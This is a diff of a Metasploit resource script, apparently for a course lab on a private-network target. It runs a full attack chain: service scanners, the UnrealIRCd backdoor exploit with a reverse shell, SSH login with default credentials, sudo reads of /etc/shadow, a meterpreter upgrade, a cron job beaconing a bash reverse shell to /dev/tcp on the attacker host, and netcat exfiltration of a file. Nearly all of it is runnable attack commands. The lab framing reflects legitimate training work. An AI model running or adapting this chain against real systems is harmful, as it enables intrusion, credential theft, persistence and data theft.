@@ -26,50 +26,47 @@ setg LHOST 192.168.175.131
 setg LPORT 4444
 setg ExitOnSession false
 
-echo === 4.2 auxiliary scanner smb_version ===
+echo === 4.2 auxiliary scanners ===
 use auxiliary/scanner/smb/smb_version
 run
-echo === 4.2 auxiliary scanner ftp_version ===
 use auxiliary/scanner/ftp/ftp_version
 run
-echo === 4.2 auxiliary scanner ssh_version ===
 use auxiliary/scanner/ssh/ssh_version
 run
 sleep 3
 
-echo === 4.3 initial foothold: default credentials over ssh, user level ===
+echo === 4.3 initial exploitation unreal_ircd backdoor 6667 ===
+use exploit/unix/irc/unreal_ircd_3281_backdoor
+set PAYLOAD cmd/unix/reverse
+set RPORT 6667
+run
+sleep 25
+sessions -l
+
+echo === 4.4 enumeration on the foothold ===
+sessions -i 1 -c "id; whoami; uname -a; pwd"
+sessions -i 1 -c "cat /etc/passwd | head -14; echo ---; netstat -ant 2>/dev/null | head -12"
+sessions -i 1 -c "ps -eo pid,user,cmd 2>/dev/null | head -12; echo ---; ls -la /home 2>/dev/null | head -10"
+
+echo === 4.4 privilege escalation: reuse the account the enumeration exposed ===
 use auxiliary/scanner/ssh/ssh_login
 set USERNAME msfadmin
 set PASSWORD msfadmin
 set STOP_ON_SUCCESS true
 set CreateSession true
 run
-sleep 8
+sleep 10
 sessions -l
+sessions -i 2 -c "id"
+sessions -i 2 -c "echo msfadmin | sudo -S -l 2>&1 | tail -6"
+sessions -i 2 -c "echo msfadmin | sudo -S -i id 2>&1 | tail -2"
+sessions -i 2 -c "echo msfadmin | sudo -S head -3 /etc/shadow 2>&1"
 
-echo === 4.4 local enumeration on the foothold ===
-sessions -i 1 -c "id; whoami; uname -a; pwd"
-sessions -i 1 -c "cat /etc/passwd | head -12; echo ---; netstat -ant 2>/dev/null | head -12"
-sessions -i 1 -c "ps -eo pid,user,cmd 2>/dev/null | head -12; echo ---; ls -la /home/msfadmin | head -10"
-
-echo === 4.4 privilege escalation: sudo rights of the foothold account ===
-sessions -i 1 -c "echo msfadmin | sudo -S -l 2>&1 | tail -6"
-sessions -i 1 -c "echo msfadmin | sudo -S id 2>&1 | tail -2"
-sessions -i 1 -c "echo msfadmin | sudo -S cat /etc/shadow 2>&1 | head -4"
-
-echo === 4.3b the same host through the samba usermap_script flaw, root shell ===
-use exploit/multi/samba/usermap_script
-set PAYLOAD cmd/unix/reverse
-set RPORT 445
-run
-sleep 25
+echo === 4.5 C2: upgrade the root session to meterpreter ===
+sessions -u 2
+sleep 50
 sessions -l
-
-echo === 4.5 C2: upgrade the ssh shell to meterpreter ===
-sessions -u 1
-sleep 45
-sessions -l
-sessions -i 3 -c "getuid; sysinfo" 2>/dev/null || sessions -i 2 -c "getuid; sysinfo"
+sessions -i 3 -c "getuid; sysinfo" 2>/dev/null || sessions -i 4 -c "getuid; sysinfo"
 
 echo === 4.5 persistence: handler on 4445 and a cron beacon on the target ===
 use exploit/multi/handler
@@ -78,19 +75,19 @@ set LPORT 4445
 set ExitOnSession false
 exploit -j
 sleep 10
-sessions -i 1 -c "crontab -l 2>/dev/null; (crontab -l 2>/dev/null; echo '* * * * * /bin/bash -c \"bash -i >& /dev/tcp/192.168.175.131/4445 0>&1\"') | crontab -; echo ---; crontab -l"
-echo === 4.5 waiting for the beacon to reconnect by itself ===
+sessions -i 2 -c "crontab -l 2>/dev/null; (crontab -l 2>/dev/null; echo '* * * * * /bin/bash -c \"bash -i >& /dev/tcp/192.168.175.131/4445 0>&1\"') | crontab -; echo ---; crontab -l"
+echo === 4.5 the beacon that reconnects by itself ===
 sleep 150
 sessions -l
 
-echo === 4.6 exfiltration: dummy file written on the target ===
-sessions -i 1 -c "echo CNE417_EXFIL_$(date -u +%Y%m%dT%H%M%SZ) > /tmp/cne417-exfil.txt; cat /tmp/cne417-exfil.txt; sha256sum /tmp/cne417-exfil.txt; ls -l /tmp/cne417-exfil.txt"
-echo === 4.6 exfiltration over netcat to 9001 ===
-sessions -i 1 -c "nc 192.168.175.131 9001 < /tmp/cne417-exfil.txt; echo exfil_rc=\$?"
+echo === 4.6 exfiltration: dummy file on the target ===
+sessions -i 2 -c "echo CNE417_EXFIL_$(date -u +%Y%m%dT%H%M%SZ) > /tmp/cne417-exfil.txt; cat /tmp/cne417-exfil.txt; sha256sum /tmp/cne417-exfil.txt; ls -l /tmp/cne417-exfil.txt"
+echo === 4.6 the same file over netcat to 9001 ===
+sessions -i 2 -c "nc 192.168.175.131 9001 < /tmp/cne417-exfil.txt; echo exfil_rc=$?"
 sleep 12
 
 echo === cleanup of the cron entry ===
-sessions -i 1 -c "crontab -r; echo cron_removed"
+sessions -i 2 -c "crontab -r; echo cron_removed"
 echo === sessions at the end ===
 sessions -l
 echo === END PART 4 ===
